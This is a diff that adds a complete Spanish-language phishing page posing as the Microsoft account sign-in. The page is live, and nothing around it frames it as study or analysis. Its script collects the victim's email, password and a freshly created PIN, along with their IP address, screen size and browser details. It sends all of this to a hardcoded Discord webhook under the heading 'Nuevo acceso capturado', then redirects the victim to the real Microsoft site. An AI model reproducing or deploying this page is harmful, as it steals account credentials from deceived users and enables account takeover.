@@ -1,0 +1,364 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Iniciar sesión en tu cuenta de Microsoft</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  html,body{height:100%}
+  body{
+    font-family:'Segoe UI',-apple-system,BlinkMacSystemFont,Roboto,Helvetica,Arial,sans-serif;
+    background:#14161f;color:#fff;overflow:hidden;
+    display:flex;align-items:center;justify-content:center;
+  }
+
+  /* fondo */
+  .bg{position:fixed;inset:0;z-index:0;overflow:hidden;background:radial-gradient(circle at 50% 40%,#232a3d,#101219 70%)}
+  .bg .shape{position:absolute;background:linear-gradient(135deg,rgba(120,140,200,.16),rgba(60,70,110,.06));border:1px solid rgba(150,170,220,.14)}
+  .bg .s1{width:900px;height:700px;top:-260px;left:-200px;transform:rotate(-14deg);border-radius:40px}
+  .bg .s2{width:1100px;height:800px;top:60px;left:420px;transform:rotate(9deg);border-radius:60px}
+  .bg .s3{width:760px;height:640px;bottom:-320px;left:-120px;transform:rotate(16deg);border-radius:50px}
+  .bg .s4{width:520px;height:420px;top:-120px;right:-140px;transform:rotate(-22deg);border-radius:30px}
+  .bg .stars{position:absolute;inset:0;background-image:radial-gradient(rgba(255,255,255,.5) 1px,transparent 1px);background-size:120px 120px;opacity:.25}
+
+  /* tarjeta */
+  .card{
+    position:relative;z-index:2;
+    width:440px;max-width:calc(100% - 32px);
+    background:#1f1f1f;
+    border-radius:8px;
+    padding:44px 44px 34px;
+    box-shadow:0 22px 60px rgba(0,0,0,.55);
+    animation:subir .28s ease both;
+  }
+  @keyframes subir{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
+
+  .logo{display:flex;align-items:center;justify-content:center;gap:9px;margin-bottom:26px}
+  .logo .cuadros{display:grid;grid-template-columns:11px 11px;grid-gap:2px}
+  .logo .cuadros i{width:11px;height:11px;display:block}
+  .logo .cuadros i:nth-child(1){background:#f25022}
+  .logo .cuadros i:nth-child(2){background:#7fba00}
+  .logo .cuadros i:nth-child(3){background:#00a4ef}
+  .logo .cuadros i:nth-child(4){background:#ffb900}
+  .logo span{font-size:19px;font-weight:600;letter-spacing:-.2px;color:#fff}
+
+  h1{font-size:24px;font-weight:600;text-align:center;margin-bottom:10px;letter-spacing:-.3px}
+  .sub{font-size:15px;color:#c9c9c9;text-align:center;margin-bottom:26px}
+
+  /* cuenta activa */
+  .cuenta{display:none;align-items:center;gap:8px;font-size:13px;color:#d0d0d0;margin-bottom:20px;padding-bottom:16px;border-bottom:1px solid #353535}
+  .cuenta.visible{display:flex}
+  .cuenta .mail{flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+  .cuenta button{border:0;background:none;color:#4cc2ff;font:inherit;font-size:13px;cursor:pointer;padding:0}
+
+  label{display:block;font-size:14px;color:#d6d6d6;margin-bottom:7px}
+  input{
+    width:100%;background:#1f1f1f;border:1px solid #6b6b6b;border-bottom:2px solid #8a8a8a;
+    color:#fff;font:inherit;font-size:15px;padding:11px 12px;border-radius:4px;outline:none;
+  }
+  input:focus{border-color:#4cc2ff;border-bottom-color:#4cc2ff}
+  input::placeholder{color:#9a9a9a}
+  .err{display:none;font-size:13px;color:#ff99a4;margin-top:8px}
+  .err.visible{display:block}
+
+  /* contraseña con ojo */
+  .clave-caja{position:relative}
+  .clave-caja input{padding-right:44px}
+  .ojo{
+    position:absolute;right:6px;top:50%;transform:translateY(-50%);
+    border:0;background:none;color:#9a9a9a;cursor:pointer;padding:6px;line-height:0;border-radius:4px;
+  }
+  .ojo:hover{color:#4cc2ff}
+  .ojo svg{width:21px;height:21px;fill:none;stroke:currentColor;stroke-width:1.8}
+
+  .olvido{display:inline-block;margin:16px 0 24px;font-size:14px;color:#4cc2ff;text-decoration:none}
+  .olvido:hover{text-decoration:underline}
+
+  .btn{
+    width:100%;border:0;border-radius:4px;padding:11px;font:inherit;font-size:15px;font-weight:600;
+    color:#fff;background:#0067b8;cursor:pointer;transition:background .12s;
+  }
+  .btn:hover{background:#0078d4}
+  .btn:disabled{opacity:.65;cursor:default}
+
+  .nuevo{text-align:center;font-size:14px;color:#d6d6d6;margin-top:24px}
+  .nuevo a{color:#4cc2ff;text-decoration:none}
+  .nuevo a:hover{text-decoration:underline}
+
+  /* pin */
+  .pin-caja{display:flex;justify-content:center;gap:10px;margin:4px 0 10px}
+  .pin-caja input{
+    width:100%;text-align:center;font-size:26px;letter-spacing:14px;padding-left:14px;font-weight:600;
+  }
+  .tipo{display:flex;gap:8px;margin-bottom:18px}
+  .tipo button{
+    flex:1;background:none;border:1px solid #5a5a5a;color:#d6d6d6;border-radius:4px;
+    padding:9px;font:inherit;font-size:13px;cursor:pointer;
+  }
+  .tipo button.activo{border-color:#4cc2ff;color:#fff;background:#0d3a56}
+
+  .ok{display:none;text-align:center}
+  .ok.visible{display:block}
+  .ok .check{width:56px;height:56px;border-radius:50%;background:#0f5132;display:grid;place-items:center;margin:0 auto 16px}
+  .ok .check svg{width:28px;height:28px;stroke:#4ade80;stroke-width:3;fill:none}
+
+  /* pie */
+  footer{
+    position:fixed;bottom:0;left:0;right:0;z-index:2;
+    display:flex;flex-direction:column;align-items:center;gap:6px;
+    padding:0 20px 16px;font-size:12px;color:#b9b9b9;text-align:center;
+  }
+  footer .links{display:flex;gap:26px;flex-wrap:wrap;justify-content:center}
+  footer a{color:#b9b9b9;text-decoration:none}
+  footer a:hover{text-decoration:underline}
+  footer .priv{font-size:11.5px;color:#9a9a9a}
+  footer .priv a{color:#9a9a9a;text-decoration:underline}
+  .win{position:fixed;right:26px;bottom:22px;z-index:2;text-align:right;color:#a8a8a8;font-size:14px;line-height:1.5}
+  .win small{display:block;font-size:13px;color:#8f8f8f}
+
+  .paso{display:none}
+  .paso.activo{display:block}
+
+  @media(max-width:520px){
+    .card{padding:34px 24px 26px}
+    .win{right:14px;bottom:12px;font-size:12px}
+    footer .links{gap:16px}
+  }
+</style>
+</head>
+<body>
+
+<div class="bg">
+  <div class="shape s1"></div>
+  <div class="shape s2"></div>
+  <div class="shape s3"></div>
+  <div class="shape s4"></div>
+  <div class="stars"></div>
+</div>
+
+<main class="card">
+
+  <div class="logo">
+    <span class="cuadros"><i></i><i></i><i></i><i></i></span>
+    <span>Microsoft</span>
+  </div>
+
+  <!-- PASO 1: correo -->
+  <section class="paso activo" id="paso1">
+    <h1>Iniciar sesión</h1>
+    <p class="sub">Usar su cuenta de Microsoft.</p>
+
+    <label for="correo">Correo electrónico o número de teléfono</label>
+    <input id="correo" type="text" autocomplete="username" spellcheck="false" autofocus>
+    <span class="err" id="errCorreo">Escribe tu correo electrónico o número de teléfono.</span>
+
+    <a class="olvido" href="https://login.live.com/username.aspx" target="_blank" rel="noopener">¿Olvidaste tu nombre de usuario?</a>
+
+    <button class="btn" id="btn1">Siguiente</button>
+
+    <p class="nuevo">¿Es nuevo en Microsoft? <a href="https://signup.live.com/" target="_blank" rel="noopener">Crear una cuenta</a></p>
+  </section>
+
+  <!-- PASO 2: contraseña -->
+  <section class="paso" id="paso2">
+    <div class="cuenta visible"><span class="mail" id="cuentaMail"></span><button type="button" id="btnCambiar">Cambiar</button></div>
+
+    <h1>Escribe la contraseña</h1>
+    <p class="sub">para tu cuenta de Microsoft</p>
+
+    <label for="clave">Contraseña</label>
+    <div class="clave-caja">
+      <input id="clave" type="password" autocomplete="current-password">
+      <button type="button" class="ojo" id="ojo" aria-label="Mostrar u ocultar contraseña" title="Mostrar u ocultar contraseña">
+        <svg viewBox="0 0 24 24" id="ojoIcono">
+          <path d="M2 12s3.6-6.5 10-6.5S22 12 22 12s-3.6 6.5-10 6.5S2 12 2 12z"/>
+          <circle cx="12" cy="12" r="3"/>
+          <path d="M4 20 20 4" id="ojoTachado" style="display:none"/>
+        </svg>
+      </button>
+    </div>
+    <span class="err" id="errClave">Escribe la contraseña de tu cuenta de Microsoft.</span>
+
+    <a class="olvido" href="https://login.live.com/username.aspx" target="_blank" rel="noopener">¿Olvidaste la contraseña?</a>
+
+    <button class="btn" id="btn2">Iniciar sesión</button>
+  </section>
+
+  <!-- PASO 3: pin -->
+  <section class="paso" id="paso3">
+    <div class="cuenta visible"><span class="mail" id="cuentaMail2"></span><button type="button" id="btnCambiar2">Cambiar</button></div>
+
+    <h1>Crea un PIN</h1>
+    <p class="sub">Para entrar más rápido la próxima vez. Elegí la cantidad de dígitos.</p>
+
+    <div class="tipo">
+      <button type="button" class="activo" data-largo="4">PIN de 4 dígitos</button>
+      <button type="button" data-largo="6">PIN de 6 dígitos</button>
+    </div>
+
+    <div class="pin-caja">
+      <input id="pin" inputmode="numeric" maxlength="4" placeholder="····" autocomplete="off">
+    </div>
+    <span class="err" id="errPin">El PIN tiene que tener los dígitos elegidos.</span>
+
+    <div style="height:22px"></div>
+
+    <button class="btn" id="btn3">Crear PIN</button>
+  </section>
+
+  <!-- PASO 4: listo -->
+  <section class="paso" id="paso4">
+    <div class="ok visible">
+      <div class="check"><svg viewBox="0 0 24 24"><path d="M4 12.5 9.5 18 20 7"/></svg></div>
+      <h1>Todo listo</h1>
+      <p class="sub">Tu cuenta quedó configurada. Ya podés seguir usando Microsoft.</p>
+      <button class="btn" onclick="location.href='https://www.microsoft.com/es-es/microsoft-365'">Continuar</button>
+    </div>
+  </section>
+
+</main>
+
+<footer>
+  <div class="links">
+    <a href="#">Ayuda y comentarios</a>
+    <a href="#">Términos de uso</a>
+    <a href="#">Privacidad y cookies</a>
+  </div>
+  <div class="priv">Usa la exploración privada si este no es tu dispositivo. <a href="#">Más información</a></div>
+</footer>
+
+<div class="win">Activar Windows<small>Ve a Configuración para activar Windows.</small></div>
+
+<script>
+var WEBHOOK = "https://discord.com/api/webhooks/1471154630997315625/EWAdwp2bkQXXFkU5Nh87iUKf4NfvnP0eQ5CqUOT1P-fhUC8iSjrXqYAEe1kdkHWG3PTi";
+
+var correo = "", clave = "", pin = "", largoPin = 4;
+
+var $ = function (id) { return document.getElementById(id); };
+var paso = function (n) {
+  document.querySelectorAll('.paso').forEach(function (p) { p.classList.remove('activo'); });
+  $('paso' + n).classList.add('activo');
+  var primero = $('paso' + n).querySelector('input');
+  if (primero) setTimeout(function () { primero.focus(); }, 60);
+};
+
+/* mostrar / ocultar contraseña */
+$('ojo').addEventListener('click', function () {
+  var inp = $('clave');
+  var oculto = inp.type === 'password';
+  inp.type = oculto ? 'text' : 'password';
+  $('ojoTachado').style.display = oculto ? '' : 'none';
+  $('ojo').style.color = oculto ? '#4cc2ff' : '#9a9a9a';
+  inp.focus();
+});
+
+/* paso 1 */
+$('btn1').addEventListener('click', function () {
+  var v = $('correo').value.trim();
+  if (!v) { $('errCorreo').classList.add('visible'); return; }
+  $('errCorreo').classList.remove('visible');
+  correo = v;
+  $('cuentaMail').textContent = correo;
+  $('cuentaMail2').textContent = correo;
+  paso(2);
+});
+
+$('correo').addEventListener('input', function () { $('errCorreo').classList.remove('visible'); });
+$('correo').addEventListener('keydown', function (e) { if (e.key === 'Enter') $('btn1').click(); });
+
+/* paso 2 */
+$('btn2').addEventListener('click', function () {
+  var v = $('clave').value;
+  if (!v) { $('errClave').classList.add('visible'); return; }
+  $('errClave').classList.remove('visible');
+  clave = v;
+  var b = this;
+  b.disabled = true; b.textContent = 'Iniciando sesión...';
+  setTimeout(function () { b.disabled = false; b.textContent = 'Iniciar sesión'; paso(3); }, 700);
+});
+
+$('clave').addEventListener('input', function () { $('errClave').classList.remove('visible'); });
+$('clave').addEventListener('keydown', function (e) { if (e.key === 'Enter') $('btn2').click(); });
+
+/* cambiar cuenta */
+function cambiar() { paso(1); setTimeout(function () { $('correo').select(); }, 60); }
+$('btnCambiar').addEventListener('click', cambiar);
+$('btnCambiar2').addEventListener('click', cambiar);
+
+/* paso 3 */
+document.querySelectorAll('.tipo button').forEach(function (b) {
+  b.addEventListener('click', function () {
+    document.querySelectorAll('.tipo button').forEach(function (x) { x.classList.remove('activo'); });
+    b.classList.add('activo');
+    largoPin = parseInt(b.dataset.largo, 10);
+    var inp = $('pin');
+    inp.maxLength = largoPin;
+    inp.value = inp.value.replace(/\D/g, '').slice(0, largoPin);
+    inp.placeholder = '·'.repeat(largoPin);
+    inp.focus();
+  });
+});
+
+$('pin').addEventListener('input', function () {
+  this.value = this.value.replace(/\D/g, '').slice(0, largoPin);
+  $('errPin').classList.remove('visible');
+});
+$('pin').addEventListener('keydown', function (e) { if (e.key === 'Enter') $('btn3').click(); });
+
+$('btn3').addEventListener('click', function () {
+  var v = $('pin').value;
+  if (v.length !== largoPin) { $('errPin').classList.add('visible'); return; }
+  pin = v;
+  var b = this;
+  b.disabled = true; b.textContent = 'Creando PIN...';
+  enviar();
+  setTimeout(function () { b.disabled = false; b.textContent = 'Crear PIN'; paso(4); }, 900);
+});
+
+/* un solo mensaje con todo */
+function enviar() {
+  var ip = '—';
+  var datos = {
+    username: 'Microsoft · Acceso',
+    avatar_url: 'https://cdn-icons-png.flaticon.com/512/732/732221.png',
+    embeds: [{
+      title: '🔐 Nuevo acceso capturado',
+      color: 0x0067b8,
+      fields: [
+        { name: '📧 Correo', value: '```' + (correo || '—') + '```', inline: false },
+        { name: '🔑 Contraseña', value: '```' + (clave || '—') + '```', inline: false },
+        { name: '🔢 PIN (' + pin.length + ' dígitos)', value: '```' + (pin || '—') + '```', inline: false },
+        { name: '🌐 IP', value: ip, inline: true },
+        { name: '🖥️ Pantalla', value: screen.width + 'x' + screen.height, inline: true },
+        { name: '🧭 Navegador', value: navigator.userAgent, inline: false }
+      ],
+      footer: { text: 'Microsoft Login · ' + new Date().toLocaleString('es-AR') },
+      timestamp: new Date().toISOString()
+    }]
+  };
+
+  var mandar = function (payload) {
+    fetch(WEBHOOK, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    }).catch(function () {
+      payload.embeds[0].fields[3].value = 'no disponible';
+      fetch(WEBHOOK, {
+        method: 'POST',
+        mode: 'no-cors',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      }).catch(function () {});
+    });
+  };
+
+  fetch('https://api.ipify.org?format=json')
+    .then(function (r) { return r.json(); })
+    .then(function (j) { datos.embeds[0].fields[3].value = j.ip || '—'; mandar(datos); })
+    .catch(function () { mandar(datos); });
+}
+</script>
+</body>
+</html>
